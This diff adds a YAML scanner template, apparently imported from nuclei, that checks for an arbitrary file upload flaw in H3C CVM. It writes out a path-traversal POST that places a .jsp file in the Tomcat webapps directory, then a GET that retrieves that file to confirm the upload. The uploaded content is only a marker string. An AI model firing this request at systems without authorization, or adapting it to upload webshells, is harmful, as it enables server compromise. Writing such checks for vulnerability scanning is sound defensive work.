@@ -1,0 +1,53 @@
+id: h3c-cvm-arbitrary-file-upload
+name: H3C CVM - Arbitrary File Upload
+author: SleepingBag945
+severity: critical
+description: An H3C CVM vulnerability allows for arbitrary file uploads. This enables attackers to upload any files they choose, acquire webshells, manipulate server permissions, and access sensitive information.
+tags:
+- h3c
+- lfi
+- instrusive
+- file-upload
+- intrusive
+- vuln
+- nuclei
+references:
+- https://github.com/zan8in/afrog/blob/main/v2/pocs/afrog-pocs/vulnerability/h3c-cvm-fileupload.yaml
+- https://github.com/tr0uble-mAker/POC-bomber/blob/main/pocs/redteam/h3c_cvm_fileupload_2022.py
+info:
+  imported-from: nuclei
+variables:
+  filename: 64ZhR
+  payload: IeMcwJph
+requests:
+- raw:
+  - 'POST /cas/fileUpload/upload?token=/../../../../../var/lib/tomcat8/webapps/cas/js/lib/buttons/64ZhR.jsp&name=222" HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-range: bytes 0-10/20
+
+    Accept-Encoding: gzip, deflate
+
+
+    IeMcwJph'
+  - 'GET /cas/js/lib/buttons/64ZhR.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "IeMcwJph")
+  - type: word
+    part: header
+    words:
+    - 'Content-Type: text/html'
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
